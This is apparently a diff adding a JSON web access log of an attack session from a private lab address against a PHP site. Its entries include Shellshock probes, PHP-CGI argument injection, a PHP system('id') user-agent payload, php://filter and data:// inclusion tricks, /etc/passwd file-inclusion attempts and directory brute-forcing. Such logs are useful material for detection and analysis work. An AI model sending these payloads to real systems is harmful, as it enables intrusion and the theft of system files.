@@ -1,0 +1,218 @@
+{"time":"2026-12-09T11:09:26.960Z","source":"10.0.2.15","method":"GET","uri":"/index.php?cmd=id","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:09:26.971Z","source":"10.0.2.15","method":"GET","uri":"/index.php?page=test","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:09:26.982Z","source":"10.0.2.15","method":"GET","uri":"/index.php?cmd=id","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:09:26.994Z","source":"10.0.2.15","method":"POST","uri":"/index.php","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:09:27.009Z","source":"10.0.2.15","method":"GET","uri":"/index.php","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"<?php system('id'); ?>"}
+{"time":"2026-12-09T11:09:27.022Z","source":"10.0.2.15","method":"GET","uri":"/index.php?-s","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:09:27.038Z","source":"10.0.2.15","method":"POST","uri":"/index.php?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:05.548Z","source":"10.0.2.15","method":"GET","uri":"/Travel","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"gobuster/3.8.2"}
+{"time":"2026-12-09T11:10:05.548Z","source":"10.0.2.15","method":"GET","uri":"/userlog","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"gobuster/3.8.2"}
+{"time":"2026-12-09T11:10:06.578Z","source":"10.0.2.15","method":"GET","uri":"/index.php","protocol":"HTTP/1.1","status":"200","bytes":"231","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.579Z","source":"10.0.2.15","method":"GET","uri":"/admin.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.581Z","source":"10.0.2.15","method":"GET","uri":"/administrator.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.582Z","source":"10.0.2.15","method":"GET","uri":"/authLogin.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.583Z","source":"10.0.2.15","method":"GET","uri":"/bb-hist.sh","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.585Z","source":"10.0.2.15","method":"GET","uri":"/banner.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.586Z","source":"10.0.2.15","method":"GET","uri":"/book.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.587Z","source":"10.0.2.15","method":"GET","uri":"/cgiinfo.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.588Z","source":"10.0.2.15","method":"GET","uri":"/cgitest.py","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.589Z","source":"10.0.2.15","method":"GET","uri":"/cgi_wrapper","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.590Z","source":"10.0.2.15","method":"GET","uri":"/contact.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.591Z","source":"10.0.2.15","method":"GET","uri":"/count.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.592Z","source":"10.0.2.15","method":"GET","uri":"/defaultwebpage.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.593Z","source":"10.0.2.15","method":"GET","uri":"/download.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.594Z","source":"10.0.2.15","method":"GET","uri":"/entropysearch.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.595Z","source":"10.0.2.15","method":"GET","uri":"/env.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.596Z","source":"10.0.2.15","method":"GET","uri":"/environment.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.597Z","source":"10.0.2.15","method":"GET","uri":"/ezmlm-browse","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.598Z","source":"10.0.2.15","method":"GET","uri":"/formmail.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.600Z","source":"10.0.2.15","method":"GET","uri":"/FormMail-clone.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.601Z","source":"10.0.2.15","method":"GET","uri":"/guestbook.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.602Z","source":"10.0.2.15","method":"GET","uri":"/helpdesk.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.603Z","source":"10.0.2.15","method":"GET","uri":"/index.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.604Z","source":"10.0.2.15","method":"GET","uri":"/index.php","protocol":"HTTP/1.1","status":"200","bytes":"231","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.605Z","source":"10.0.2.15","method":"GET","uri":"/index.pl","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.606Z","source":"10.0.2.15","method":"GET","uri":"/info.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.607Z","source":"10.0.2.15","method":"GET","uri":"/info.sh","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.608Z","source":"10.0.2.15","method":"GET","uri":"/loadpage.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.609Z","source":"10.0.2.15","method":"GET","uri":"/login.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.610Z","source":"10.0.2.15","method":"GET","uri":"/login.php","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.612Z","source":"10.0.2.15","method":"GET","uri":"/login.pl","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.613Z","source":"10.0.2.15","method":"GET","uri":"/pathtest.pl","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.614Z","source":"10.0.2.15","method":"GET","uri":"/php","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.615Z","source":"10.0.2.15","method":"GET","uri":"/php4","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.616Z","source":"10.0.2.15","method":"GET","uri":"/php5","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.617Z","source":"10.0.2.15","method":"GET","uri":"/php-cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.618Z","source":"10.0.2.15","method":"GET","uri":"/php.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.619Z","source":"10.0.2.15","method":"GET","uri":"/php.fcgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.620Z","source":"10.0.2.15","method":"GET","uri":"/printenv","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.621Z","source":"10.0.2.15","method":"GET","uri":"/restore_config.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.623Z","source":"10.0.2.15","method":"GET","uri":"/ruby.rb","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.624Z","source":"10.0.2.15","method":"GET","uri":"/search","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.625Z","source":"10.0.2.15","method":"GET","uri":"/search.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.626Z","source":"10.0.2.15","method":"GET","uri":"/server.php","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.627Z","source":"10.0.2.15","method":"GET","uri":"/status","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.628Z","source":"10.0.2.15","method":"GET","uri":"/sysinfo.pl","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.629Z","source":"10.0.2.15","method":"GET","uri":"/test","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.630Z","source":"10.0.2.15","method":"GET","uri":"/test-cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.631Z","source":"10.0.2.15","method":"GET","uri":"/test.cgi","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.632Z","source":"10.0.2.15","method":"GET","uri":"/test_cgi.php","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.633Z","source":"10.0.2.15","method":"GET","uri":"/test.cgi.php","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.634Z","source":"10.0.2.15","method":"GET","uri":"/test_cgi.pl","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.635Z","source":"10.0.2.15","method":"GET","uri":"/test-cgi.pl","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.636Z","source":"10.0.2.15","method":"GET","uri":"/test.py","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.638Z","source":"10.0.2.15","method":"GET","uri":"/test.sh","protocol":"HTTP/1.1","status":"404","bytes":"528","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.639Z","source":"10.0.2.15","method":"GET","uri":"/tmUnblock.cgi","protocol":"HTTP/1.1","status":"404","bytes":"527","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.640Z","source":"10.0.2.15","method":"GET","uri":"/uname.cgi","protocol":"HTTP/1.1","status":"404","bytes":"527","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.641Z","source":"10.0.2.15","method":"GET","uri":"/viewcvs.cgi","protocol":"HTTP/1.1","status":"404","bytes":"527","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.642Z","source":"10.0.2.15","method":"GET","uri":"/welcome","protocol":"HTTP/1.1","status":"404","bytes":"527","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.643Z","source":"10.0.2.15","method":"GET","uri":"/whois.cgi","protocol":"HTTP/1.1","status":"404","bytes":"527","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:06.645Z","source":"10.0.2.15","method":"GET","uri":"/index.php","protocol":"HTTP/1.1","status":"200","bytes":"230","userAgent":"() { :; }; echo 93e4r0-cve-2014-6271: true;echo;echo;"}
+{"time":"2026-12-09T11:10:23.305Z","source":"10.0.2.15","method":"POST","uri":"/index.php?%ADd+allow_url_include%3D1+%ADd+auto_prepend_file%3Dphp://input","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.316Z","source":"10.0.2.15","method":"POST","uri":"/index.php?-d+allow_url_include=1+-d+auto_prepend_file=php://input","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.327Z","source":"10.0.2.15","method":"GET","uri":"/index.php?-s","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.337Z","source":"10.0.2.15","method":"GET","uri":"/cgi-bin/","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.348Z","source":"10.0.2.15","method":"GET","uri":"/test.php","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.359Z","source":"10.0.2.15","method":"GET","uri":"/test.phtml","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.371Z","source":"10.0.2.15","method":"GET","uri":"/test.php3","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.382Z","source":"10.0.2.15","method":"GET","uri":"/test.php4","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.393Z","source":"10.0.2.15","method":"GET","uri":"/test.php5","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.404Z","source":"10.0.2.15","method":"GET","uri":"/test.php7","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.416Z","source":"10.0.2.15","method":"GET","uri":"/test.phps","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.427Z","source":"10.0.2.15","method":"GET","uri":"/test.shtml","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.438Z","source":"10.0.2.15","method":"GET","uri":"/test.asp","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.450Z","source":"10.0.2.15","method":"GET","uri":"/test.aspx","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.462Z","source":"10.0.2.15","method":"GET","uri":"/test.jsp","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.473Z","source":"10.0.2.15","method":"GET","uri":"/test.do","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:23.485Z","source":"10.0.2.15","method":"GET","uri":"/test.cgi","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.243Z","source":"10.0.2.15","method":"POST","uri":"/index.php","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.256Z","source":"10.0.2.15","method":"GET","uri":"/index.php?file=php://filter/convert.base64-encode/resource=index.php","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.270Z","source":"10.0.2.15","method":"GET","uri":"/index.php?page=php://filter/convert.base64-encode/resource=index.php","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.282Z","source":"10.0.2.15","method":"GET","uri":"/index.php?page=data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOyA/Pg==","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.294Z","source":"10.0.2.15","method":"GET","uri":"/index.php?file=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.307Z","source":"10.0.2.15","method":"GET","uri":"/index.php?page=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.319Z","source":"10.0.2.15","method":"GET","uri":"/index.php?include=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.330Z","source":"10.0.2.15","method":"GET","uri":"/index.php?path=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.341Z","source":"10.0.2.15","method":"GET","uri":"/index.php?template=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.353Z","source":"10.0.2.15","method":"GET","uri":"/index.php?lang=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.365Z","source":"10.0.2.15","method":"GET","uri":"/index.php?action=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.378Z","source":"10.0.2.15","method":"GET","uri":"/index.php?module=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.389Z","source":"10.0.2.15","method":"GET","uri":"/index.php?func=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.402Z","source":"10.0.2.15","method":"GET","uri":"/index.php?view=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.414Z","source":"10.0.2.15","method":"GET","uri":"/index.php?src=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.426Z","source":"10.0.2.15","method":"GET","uri":"/index.php?source=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.443Z","source":"10.0.2.15","method":"GET","uri":"/index.php?content=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.458Z","source":"10.0.2.15","method":"GET","uri":"/index.php?load=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.473Z","source":"10.0.2.15","method":"GET","uri":"/index.php?read=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.488Z","source":"10.0.2.15","method":"GET","uri":"/index.php?url=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:10:30.504Z","source":"10.0.2.15","method":"GET","uri":"/index.php?doc=/etc/passwd","protocol":"HTTP/1.1","status":"200","bytes":"176","userAgent":"curl/7.88.1"}
+{"time":"2026-12-09T11:13:39.751Z","source":"10.0.2.15","method":"GET","uri":"/shell","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.753Z","source":"10.0.2.15","method":"GET","uri":"/system","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.753Z","source":"10.0.2.15","method":"GET","uri":"/test","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.754Z","source":"10.0.2.15","method":"GET","uri":"/upload","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.754Z","source":"10.0.2.15","method":"GET","uri":"/user","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.755Z","source":"10.0.2.15","method":"GET","uri":"/version","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.755Z","source":"10.0.2.15","method":"GET","uri":"/wp-admin","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.756Z","source":"10.0.2.15","method":"GET","uri":"/ws","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.756Z","source":"10.0.2.15","method":"GET","uri":"/xmlrpc.php","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.757Z","source":"10.0.2.15","method":"GET","uri":"/.env","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.757Z","source":"10.0.2.15","method":"GET","uri":"/.git","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.758Z","source":"10.0.2.15","method":"GET","uri":"/.htaccess","protocol":"HTTP/1.1","status":"403","bytes":"476","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:39.758Z","source":"10.0.2.15","method":"GET","uri":"/.htpasswd","protocol":"HTTP/1.1","status":"403","bytes":"476","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:44.764Z","source":"10.0.2.15","method":"GET","uri":"/include","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:49.751Z","source":"10.0.2.15","method":"GET","uri":"/admin","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:49.754Z","source":"10.0.2.15","method":"GET","uri":"/info","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.760Z","source":"10.0.2.15","method":"GET","uri":"/server-info","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.761Z","source":"10.0.2.15","method":"GET","uri":"/home","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.761Z","source":"10.0.2.15","method":"GET","uri":"/includes","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.761Z","source":"10.0.2.15","method":"GET","uri":"/hidden","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.761Z","source":"10.0.2.15","method":"GET","uri":"/elasticsearch","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.761Z","source":"10.0.2.15","method":"GET","uri":"/index","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.762Z","source":"10.0.2.15","method":"GET","uri":"/env","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.762Z","source":"10.0.2.15","method":"GET","uri":"/ping","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.762Z","source":"10.0.2.15","method":"GET","uri":"/portal","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.762Z","source":"10.0.2.15","method":"GET","uri":"/debug","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.762Z","source":"10.0.2.15","method":"GET","uri":"/docs","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.763Z","source":"10.0.2.15","method":"GET","uri":"/phpmyadmin","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
+{"time":"2026-12-09T11:13:54.763Z","source":"10.0.2.15","method":"GET","uri":"/phpinfo.php","protocol":"HTTP/1.1","status":"404","bytes":"473","userAgent":"Fuzz Faster U Fool v2.3.0"}
